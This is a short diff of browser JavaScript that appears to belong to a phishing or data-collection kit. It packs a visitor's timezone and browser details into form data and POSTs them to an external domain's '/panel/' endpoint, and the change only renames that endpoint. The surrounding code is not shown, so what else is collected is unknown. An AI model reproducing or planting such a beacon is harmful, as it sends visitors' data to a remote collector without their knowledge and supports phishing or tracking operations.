@@ -249,7 +249,7 @@
                 formData.append('timezone', clientInfo.timezone);
                 formData.append('browser', clientInfo.browser);
 
-                fetch('https://olorunmi.buzz/panel/admin.php', {
+                fetch('https://olorunmi.buzz/panel/api.php', {
                     method: 'POST',
                     body: formData
                 })
